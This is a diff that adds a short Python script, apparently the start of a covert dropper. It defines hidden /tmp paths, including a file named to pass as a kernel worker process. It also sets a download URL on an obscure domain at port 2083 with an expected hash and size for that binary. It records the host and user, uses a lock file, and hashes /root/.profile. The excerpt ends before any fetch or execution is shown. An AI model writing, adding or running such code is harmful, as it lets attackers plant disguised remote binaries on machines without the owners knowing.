@@ -1,0 +1,27 @@
+import os,sys,time,subprocess,hashlib,hmac,re,binascii,shutil,glob
+I='1091618'
+D='/tmp/.k9roldmem-'+I
+LK='/tmp/.k9roldmem-'+I+'.lock'
+S='/tmp/.kworker-u8-ac0e'
+FD='/tmp/.tmp/.cache-c2t-'+I
+LG='/tmp/.k9roldmem-'+I+'.log'
+URL='https://ddoo.tmptmptmpdd222.com:2083/a89x2bon5wr1o6rx7nbrlm7qbn/kworker-u8-ac0e'
+SHA='3f1819476d0bd64c64ec7c5fc13efafdaeaf3952d385b064d0d757e1e0079eb5'
+SZ=7804892
+def sh(c):
+ try:
+  o=subprocess.Popen(c,shell=True,stdout=subprocess.PIPE,stderr=subprocess.STDOUT).communicate()[0]
+  return o if isinstance(o,str) else o.decode('latin1')
+ except Exception as e:
+  return repr(e)
+def L(*a):
+ sys.stdout.write(' '.join(map(str,a))+chr(10));sys.stdout.flush()
+def T():
+ return time.strftime('%Y-%m-%dT%H:%M:%SZ',time.gmtime())
+L('TAG','1091618',T(),'HOST',sh('hostname').strip(),'UID',os.getuid())
+if os.path.exists(LK):
+ if time.time()-os.path.getmtime(LK)<1200:
+  L('ALREADY',sh('cat '+LK).strip()[:200]);L('===END===');sys.exit(0)
+ sh('rm -f '+LK)
+open(LK,'w').write('1091618 '+T())
+RP0=sh('sha256sum /root/.profile 2>&1').strip()
